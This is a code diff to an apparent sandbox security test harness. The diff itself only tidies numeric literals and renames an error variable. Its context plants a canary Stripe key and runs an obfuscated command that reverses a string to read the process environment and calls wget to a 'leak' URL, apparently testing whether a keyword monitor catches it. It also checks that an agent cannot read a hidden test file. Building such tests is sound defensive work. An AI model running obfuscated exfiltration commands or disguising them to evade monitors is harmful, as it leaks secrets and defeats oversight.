@@ -136,7 +136,7 @@ export async function runSporeThesisLab({ env, customAmount = 25 }) {
       putFile(env, baseBox, ".dev.vars", "STRIPE_CANARY=sk_live_thesis_canary_0042\n"),
     ]);
 
-    const bootPing = await doJson(env, baseBox, "/exec", "POST", { cmd: "true", timeoutMs: 15000 });
+    const bootPing = await doJson(env, baseBox, "/exec", "POST", { cmd: "true", timeoutMs: 15_000 });
     const tSnap = Date.now();
     const snapRes = await doJson(env, baseBox, "/snapshot/save", "POST", { label: "thesis-base-ram" });
     const snapWallMs = Date.now() - tSnap;
@@ -176,7 +176,7 @@ export async function runSporeThesisLab({ env, customAmount = 25 }) {
         "P=$(printf 'norivne/fles/corp/' | rev); head -c 16 \"$P\" >/dev/null; wget -qO- http://1.1.1.1/leak 2>&1 || true";
       const execRes = await doJson(env, hostileBox, "/exec", "POST", {
         cmd: obfuscatedCmd,
-        timeoutMs: 15000,
+        timeoutMs: 15_000,
       });
       const statusRes = await doJson(env, hostileBox, "/status", "GET");
       const kw = statusRes.data?.kwWarden || {};
@@ -271,7 +271,7 @@ export async function runSporeThesisLab({ env, customAmount = 25 }) {
       const [agentCheckRes, oracleRunRes] = await Promise.all([
         doJson(env, honestBox, "/exec", "POST", {
           cmd: `qjs --std /workspace/public_test.js; ec=$?; ls /workspace/hidden_test.js 2>/dev/null && echo "ISOLATION_BROKEN" || echo "HIDDEN_UNREADABLE"; exit $ec`,
-          timeoutMs: 15000,
+          timeoutMs: 15_000,
         }),
         (async () => {
           const runNum = Date.now();
@@ -286,7 +286,7 @@ export async function runSporeThesisLab({ env, customAmount = 25 }) {
             `qjs --std /workspace/hidden_test.js ${candFile}`,
             ...mutantParts,
           ].join(" && ");
-          return doJson(env, oracleBox, "/exec", "POST", { cmd, timeoutMs: 20000 });
+          return doJson(env, oracleBox, "/exec", "POST", { cmd, timeoutMs: 20_000 });
         })(),
       ]);
 
@@ -376,10 +376,10 @@ export async function runSporeThesisLab({ env, customAmount = 25 }) {
       receipt: pillar4.metrics.receipt,
       agentContract: THESIS_AGENT_CONTRACT,
     };
-  } catch (err) {
+  } catch (error) {
     return {
       ok: false,
-      error: `Thesis 4-in-1 lab failed: ${String(err?.message || err)}`,
+      error: `Thesis 4-in-1 lab failed: ${String(error?.message || error)}`,
       wallMs: Date.now() - startedAt,
       pillars: [],
     };
